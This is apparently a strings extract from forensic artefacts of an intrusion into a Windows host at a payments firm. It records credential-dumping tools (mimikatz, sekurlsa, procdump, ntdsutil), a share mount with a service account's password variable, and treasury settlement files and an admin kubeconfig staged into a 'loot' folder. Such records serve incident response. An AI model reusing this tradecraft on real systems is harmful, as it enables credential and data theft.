+      4 :\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.Broke
+      4 \Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Caches\{3DA71D5A-20CC-432F-A115-DFE92379E91F}.3.ver0x0000000000000007.db
+      4 \Users\adm.r.cruz\A
+      4 Treasury\Settlemen
+      4 TEMP=C:\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\AC\Temp
+      4 Start IWbemServices::ExecMethod - ROOT\CIMV2 : Win32_Process::Create
+      4 SSH\;C:\Users\adm.r.cruz\AppData
+      4 SELECT * FROM Win32_ProcessStartTrace WHERE ProcessName = 'wsmprovhost.exe'
+      4 sekurlsa
+      4 schtasks.exe /create
+      4 s\adm.r.cruz\NTUSER.DAT
+      4 s\adm.r.cruz\NTUSER.DA
+      4 s\adm.r.cruz\nt
+      4 s\adm.r.cruz\AppData\Roa
+      4 rs\adm.r.cruz\AppData\Roaming\Microsoft\SystemCertificates\My
+      4 rs\adm.r.cruz\AppData\Roaming
+      4 rclone/
+      4 procdump\x64\dbghel
+      4 \procdump\x64\db
+      4 procdump\x6
+      4 procdump <pid> <path> Create a process minidump.
+      4 procdump.exe
+      4 <procdump64.exeX
+      4 <procdump64.exeH
+      4 procdump6
+      4 ParameterBinding(Write-Verbose): name="Message"; value="Adding 'C:\Temp\i267\loot\186__Treasury__Settlements__settlement_batch_2026-11-25.csv'."
+      4 ParameterBinding(Write-Verbose): name="Message"; value="Adding 'C:\Temp\i267\loot\148__Treasury__Settlements__SETTLE-20261206-0515.sig'."
+      4 ParameterBinding(Select-Object): name="InputObject"; value="Treasury"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="=== Treasury"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Treasury_Committee_Minutes_Nov2026.docx|38384|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-29.csv|450|2026-12-04"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-28.csv|451|2026-12-04"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-27.csv|445|2026-12-04"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-26.csv|447|2026-12-04"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-25.csv|450|2026-12-04"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-24.csv|450|2026-12-04"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-2315.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-2315.csv|132|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-2215.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-2215.csv|132|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-2115.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-2115.csv|132|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-2015.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-2015.csv|132|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-1915.csv|132|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-1815.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-1815.csv|132|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-1715.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-1715.csv|132|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-1615.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-1615.csv|132|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-1515.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-1515.csv|132|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-1415.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-1415.csv|132|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-1315.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-1315.csv|132|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-1215.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-1115.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-1115.csv|132|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-1015.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-1015.csv|6592|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0915.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0915.csv|7271|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0815.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0815.csv|7301|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0715.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0715.csv|7318|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0615.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0615.csv|7239|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0515.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0515.csv|7282|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0415.csv|7300|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0315.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0315.csv|7289|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0215.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0215.csv|7318|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0211.sig|98|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0211.csv|7340|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-2115.sig|98|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-2115.csv|7252|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-2015.sig|98|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-2015.csv|7310|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-1915.sig|98|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-1915.csv|7274|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-1815.sig|98|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-1815.csv|7323|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-1715.csv|7222|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-1707.sig|98|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-1707.csv|7312|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-1515.sig|98|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-1515.csv|7240|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-1415.sig|98|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-1415.csv|7285|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-1315.sig|98|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-1315.csv|7318|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-1215.sig|98|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-1215.csv|7261|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-1115.sig|98|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-1115.csv|7312|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-1015.sig|98|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-0915.sig|98|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-0915.csv|7292|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-0815.sig|98|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-0815.csv|7282|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-0715.sig|98|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Settlements\SETTLE-20261205-0715.csv|7308|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Safeguarding_Statement_Nov2026.pdf|982|2026-12-04"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Safeguarding_Reconciliation_Dec2026.xlsx|5404|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Nostro_Reconciliation_Nov2026.xlsx|1858|2026-12-04"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Liquidity_Forecast_13wk_Dec2026.xlsx|5837|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\FX_Rates_Daily_Nov2026.xlsx|2233|2026-12-04"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\DecemberSettlements-2026\Settlements\Settlement_Batches_2026-12-04.csv|252|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\DecemberSettlements-2026\Exceptions\Settlement_Exceptions_Dec2026.xlsx|4410|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\DecemberSettlements-2026\Exceptions\Settlement_Exception_Register.csv|340|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\DecemberSettlements-2026\Exceptions\Exception_Review_Memo.docx|37528|2026-12-06"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Correspondent_Bank_Limits_2026.pdf|3004|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\Treasury\Bank_Account_Register_2026.xlsx|5885|2026-12-05"
+      4 ParameterBinding(Out-Default): name="InputObject"; value="F|C:\CorpData\IT\Runbooks\k8s\admin.kubeconfig|2300|2026-12-06"
+      4 ParameterBinding(Invoke-WebRequest): name="Uri"; value="https://login.microsoftonline.com/074e3f93-4944-43f3-9f8d-6847e6bd7e04/oauth2/v2.0/token"
+      4 ParameterBinding(Invoke-WebRequest): name="Method"; value="Get"
+      4 ParameterBinding(Get-SmbShare): name="Name"; value="Treasury"
+      4 ParameterBinding(Get-SmbShareAccess): name="Name"; value="Treasury"
+      4 ParameterBinding(Format-Table): name="InputObject"; value="@{Name=Treasury; Path=C:\CorpData\Treasury}"
+      4 ParameterBinding(Format-Table): name="InputObject"; value="@{Mode=d-----; Name=Treasury}"
+      4 or\\*\Treasury
+      4 OFILE=C:\Users\adm.r.cruz
+      4 ntdsutil
+      4   & net use $d "\\10.10.1.15\$s" /user:corp.mizanchain.com\svc_settle $PW 2>&1 | Out-String
+      4 n\??\C:\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\Settings\settings.dat
+      4 MIZANadm.r.cruzweb01
+      4 mimikatz.exe
+      4 Microsoft.Management.Infrastructure.CimInstance#root/cimv2/Win32_Process
+      4                       "mail":  "adm.r.cruz@mizanchain.com",
+      4 L.adm.r.cruz.cdpresource
+      4                       "jobTitle":  "Treasury Analyst",
+      4 IT\Runbooks\k8s\admin.kubeconfig
+      4 Global\C::Users:adm.r.cruz
+      4 file:///C:/Users/adm.r.cruz/Videos/desktop.ini
+      4 ExecQueryAsync: select __RELPATH, ProcessId, CreationDate, UserModeTime, KernelModeTime from Win32_Process
+      4 d----- Treasury
+      4 \Device\HarddiskVolume3\Windows\system32\certutil.exe
+      4 \Device\HarddiskVolume3\Users\adm.r.<REDACTED-B64>.xml
+      4 \Device\HarddiskVolume3\Users\adm.r.<REDACTED-B64>.tbres
+      4 \Device\HarddiskVolume3\Users\adm.r.<REDACTED-B64>.db-wal
+      4 \Device\HarddiskVolume3\Users\adm.r.<REDACTED-B64>.db
+      4 \Device\HarddiskVolume3\Users\adm.r.<REDACTED-B64>.cdp
+      4 \Device\HarddiskVolume3\Users\adm.r.<REDACTED-B64>_509eedf3-f742-4fff-8e08-5e5baa5019fd
+      4 \Device\HarddiskVolume3\Users\adm.r.<REDACTED-B64>_49536AB5156BDD74EFF881D01C36A419
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\NTUSER.DAT{1786e709-dec0-11f1-9a89-00155d01df07}.TM
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\ntuser.dat
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Windows PowerShell\Windows PowerShell 5.1 (x86).lnk
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Windows PowerShell\Windows PowerShell 5.1.lnk
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\System Tools\Run.lnk
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\System Tools\Control Panel.lnk
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\System Tools\Command Prompt.lnk
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\desktop.ini
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\File Explorer.lnk
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Administrative Tools.lnk
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Administrative Tools\desktop.ini
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Accessibility\VoiceAccess.lnk
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Accessibility\On-Screen Keyboard.lnk
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Accessibility\Narrator.lnk
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Accessibility\Magnify.lnk
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Accessibility\LiveCaptions.lnk
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Recent\desktop.ini
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Libraries\desktop.ini
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Protect\SYNCHIST
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Protect\S-1-5-21-2125119760-3374649821-188723107-1127\8f55e1c6-21de-482a-b395-e26b0da0bd22
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Protect\CREDHIST
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Internet Explorer\Quick Launch\User Pinned\TaskBar\Microsoft Edge.lnk
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Internet Explorer\Quick Launch\User Pinned\TaskBar\File Explorer.lnk
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Internet Explorer\Quick Launch\User Pinned\TaskBar\desktop.ini
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\TempState\TileCache_100_4_PNGEncoded_Header.bin
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\TempState\TileCache_100_4_PNGEncoded_Data.bin
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\TempState\prep_Form_JSI_API_not_a_real_file_Hermes_perf.cache
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\TempState\prep_Activatable Class_Hermes_perf.cache
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\Settings\settings.dat.LOG2
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\Settings\settings.dat.LOG1
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\Settings\settings.dat
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\LocalState\start2.bin
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\Settings\settings.dat.LOG2
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\Settings\settings.dat.LOG1
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\Settings\settings.dat
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\LocalState\Search\settings.db-wal
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\LocalState\Search\AppsIndex.db-wal
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\LocalState\Search\AppsIndex.db-shm
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\LocalState\Search\AppsIndex.db
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\AC\Microsoft\CryptnetUrlCache\MetaData
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\WebCacheLock.dat
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\UsrClass.dat{de184b1a-f03d-11f1-9a8c-e4fade45b45c}.TM
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Notifications\WPNPRMRY.tmp
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Caches\{203573DF-B905-4D30-88C9-B63C603DA134}.3.ver0x0000000000000001.db
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Burn\Burn\desktop.ini
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Microsoft\Vault\4BF4C442-9B8A-41A0-B380-DD4A704DDB28\Policy.vpol
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Microsoft\PenWorkspace\DiscoverCacheData.dat
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Microsoft\Edge\User Data\Default\Secure Preferences
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Microsoft\Edge\User Data\Default\Preferences
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\LocalLow\Microsoft\CryptnetUrlCache\MetaData
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\ConnectedDevicesPlatform\L.adm.r.cruz.cdpresource
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\ConnectedDevicesPlatform\L.adm.r.cruz.cdp
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\ConnectedDevicesPlatform\L.adm.r.cruz\ActivitiesCache.db-wal
+      4 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\ConnectedDevicesPlatform\Connected Devices Platform certificates.sst
+      4 \Device\HarddiskVolume3\Temp\i267\loot\99__Treasury__Liquidity_Forecast_13wk_Dec2026.xlsx
+      4 \Device\HarddiskVolume3\Temp\i267\loot\98__Treasury__FX_Rates_Daily_Nov2026.xlsx
+      4 \Device\HarddiskVolume3\Temp\i267\loot\97__Treasury__Correspondent_Bank_Limits_2026.pdf
+      4 \Device\HarddiskVolume3\Temp\i267\loot\96__Treasury__Bank_Account_Register_2026.xlsx
+      4 \Device\HarddiskVolume3\Temp\i267\loot\79__IT__Runbooks__k8s__admin.kubeconfig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\191__Treasury__Settlements__settlement_batch_2026-11-30.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\190__Treasury__Settlements__settlement_batch_2026-11-29.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\189__Treasury__Settlements__settlement_batch_2026-11-28.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\188__Treasury__Settlements__settlement_batch_2026-11-27.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\187__Treasury__Settlements__settlement_batch_2026-11-26.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\186__Treasury__Settlements__settlement_batch_2026-11-25.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\185__Treasury__Settlements__settlement_batch_2026-11-24.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\184__Treasury__Settlements__SETTLE-20261206-2315.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\183__Treasury__Settlements__SETTLE-20261206-2315.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\182__Treasury__Settlements__SETTLE-20261206-2215.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\181__Treasury__Settlements__SETTLE-20261206-2215.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\180__Treasury__Settlements__SETTLE-20261206-2115.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\179__Treasury__Settlements__SETTLE-20261206-2115.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\178__Treasury__Settlements__SETTLE-20261206-2015.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\175__Treasury__Settlements__SETTLE-20261206-1915.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\173__Treasury__Settlements__SETTLE-20261206-1815.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\170__Treasury__Settlements__SETTLE-20261206-1615.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\169__Treasury__Settlements__SETTLE-20261206-1615.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\168__Treasury__Settlements__SETTLE-20261206-1515.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\167__Treasury__Settlements__SETTLE-20261206-1515.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\165__Treasury__Settlements__SETTLE-20261206-1415.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\164__Treasury__Settlements__SETTLE-20261206-1315.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\163__Treasury__Settlements__SETTLE-20261206-1315.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\162__Treasury__Settlements__SETTLE-20261206-1215.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\161__Treasury__Settlements__SETTLE-20261206-1215.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\160__Treasury__Settlements__SETTLE-20261206-1115.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\159__Treasury__Settlements__SETTLE-20261206-1115.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\158__Treasury__Settlements__SETTLE-20261206-1015.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\157__Treasury__Settlements__SETTLE-20261206-1015.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\156__Treasury__Settlements__SETTLE-20261206-0915.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\155__Treasury__Settlements__SETTLE-20261206-0915.csv
